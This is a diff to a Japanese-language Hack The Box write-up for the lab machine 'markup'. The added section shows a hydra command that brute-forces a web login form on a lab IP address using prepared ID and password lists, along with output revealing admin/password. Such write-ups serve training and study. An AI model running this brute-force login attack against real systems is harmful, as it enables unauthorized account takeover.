@@ -86,6 +86,22 @@ password: tekitou
 ```
 
 ### ブラウザにログインして、それっぽいID/PWで試し見る
+#hydra で事前に用意したID/Passのそれぞれの組み合わせでログインできないかBruteForceで試す。
+
+```
+┌──(kali㉿kali)-[~/htb/markup]
+└─$ hydra -L ids.txt -P pass.txt 10.129.95.225 http-post-form "/:username=^USER^&password=^PASS^:Wrong Credentials"
+Hydra v9.1 (c) 2020 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2021-11-22 09:05:29
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 50 login tries (l:5/p:10), ~4 tries per task
+[DATA] attacking http-post-form://10.129.95.225:80/:username=^USER^&password=^PASS^:Wrong Credentials
+[80][http-post-form] host: 10.129.95.225   login: admin   password: password
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2021-11-22 09:05:35
+
+```
+
 ```text
 admin:admin
 guest:guest
